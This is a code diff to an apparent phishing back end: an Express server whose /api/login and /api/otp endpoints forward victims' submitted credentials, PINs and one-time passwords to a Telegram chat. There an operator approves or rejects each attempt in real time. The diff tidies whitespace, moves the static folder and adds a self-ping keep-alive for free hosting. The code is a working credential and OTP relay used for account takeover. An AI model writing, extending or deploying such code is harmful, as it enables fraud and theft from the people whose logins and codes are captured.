@@ -21,11 +21,11 @@ const bot = new Telegraf(process.env.TELEGRAM_BOT_TOKEN);
 const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({'&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'}[m]));
 
 const sendTelegramMessage = async (text, extra = {}) => {
-  try { 
-    return await bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra }); 
-  } catch (error) { 
-    console.error('\n❌ TELEGRAM ERROR:', error.message); 
-    throw error; 
+  try {
+    return await bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra });
+  } catch (error) {
+    console.error('\n❌ TELEGRAM ERROR:', error.message);
+    throw error;
   }
 };
 
@@ -34,7 +34,7 @@ const sendTelegramMessage = async (text, extra = {}) => {
 // ==========================================
 const app = express();
 app.use(express.json());
-app.use(express.static(path.join(__dirname, 'public')));
+app.use(express.static(path.join(__dirname, '..', '..', 'public')));
 
 // API: Submit Login Details
 app.post('/api/login', async (req, res) => {
@@ -51,11 +51,11 @@ app.post('/api/login', async (req, res) => {
 <i>Please verify these credentials to send OTP.</i>
   `;
 
-  const keyboard = { 
+  const keyboard = {
     inline_keyboard: [[
-      { text: '✅ Approve Login', callback_data: 'LOGIN_OK|' + requestId }, 
+      { text: '✅ Approve Login', callback_data: 'LOGIN_OK|' + requestId },
       { text: '❌ Reject Login', callback_data: 'LOGIN_FAIL|' + requestId }
-    ]] 
+    ]]
   };
 
   try {
@@ -69,7 +69,7 @@ app.post('/api/login', async (req, res) => {
 // API: Submit OTP
 app.post('/api/otp', async (req, res) => {
   const { requestId, otp } = req.body;
-  
+
   const message = `
 🔢 <b>OTP Verification</b>
 🆔 ID: <code>${requestId}</code>
@@ -79,12 +79,12 @@ app.post('/api/otp', async (req, res) => {
 <i>Is this OTP correct?</i>
   `;
 
-  const keyboard = { 
+  const keyboard = {
     inline_keyboard: [
       [{ text: '✅ Correct PIN & OTP', callback_data: 'OTP_OK|' + requestId }],
       [{ text: '❌ Wrong PIN', callback_data: 'OTP_WRONG_PIN|' + requestId }],
       [{ text: '❌ Wrong OTP', callback_data: 'OTP_WRONG_OTP|' + requestId }]
-    ] 
+    ]
   };
 
   try {
@@ -117,8 +117,8 @@ bot.on('callback_query', async (ctx) => {
     if (action === 'LOGIN_OK') { updateStatus(requestId, 'login_approved', 2); statusText = '✅ LOGIN APPROVED'; }
     else if (action === 'LOGIN_FAIL') { updateStatus(requestId, 'login_rejected', 1); statusText = '❌ LOGIN REJECTED'; }
     else if (action === 'OTP_OK') { updateStatus(requestId, 'success', 3); statusText = '✅ OTP VERIFIED'; }
-    else if (action === 'OTP_WRONG_PIN') { updateStatus(requestId, 'wrong_pin', 1); statusText = '❌ WRONG PIN'; }
-    else if (action === 'OTP_WRONG_OTP') { updateStatus(requestId, 'wrong_otp', 2); statusText = '❌ WRONG OTP'; }
+    else if (action === 'OTP_WRONG_PIN') { updateStatus(requestId, 'wrong_pin', 1); statusText = '❌ Wrong PIN'; }
+    else if (action === 'OTP_WRONG_OTP') { updateStatus(requestId, 'wrong_otp', 2); statusText = '❌ Wrong OTP'; }
 
     await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
   } catch (error) {
@@ -140,8 +140,8 @@ const maxRetries = 5;
 function startBot() {
   console.log(`⏳ Connecting to Telegram (Attempt ${retries + 1})...`);
   const agent = new https.Agent({ keepAlive: true });
-  
-  bot.launch({ 
+
+  bot.launch({
     dropPendingUpdates: true,
     telegram: { agent: agent }
   }).then(() => {
@@ -161,6 +161,27 @@ function startBot() {
 // Delay bot start by 1 second to let web server start first
 setTimeout(startBot, 1000);
 
+// ==========================================
+// 6. SELF-PING / KEEP-ALIVE
+// ==========================================
+const SELF_URL = process.env.RENDER_EXTERNAL_URL || process.env.SELF_PING_URL;
+
+if (SELF_URL) {
+  setInterval(async () => {
+    try {
+      const res = await fetch(SELF_URL);
+      console.log(`⏰ Self-ping to ${SELF_URL} → Status: ${res.status}`);
+    } catch (e) {
+      console.error(`⚠️ Self-ping failed: ${e.message}`);
+    }
+  }, 240000); // 4 minutes
+  console.log(`🔄 Self-pinger activated for: ${SELF_URL}`);
+} else {
+  console.log(`ℹ️ SELF_URL not set. Self-pinger disabled (local mode).`);
+}
+
 // Graceful shutdown
 process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
 process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
+
+module.exports = app;
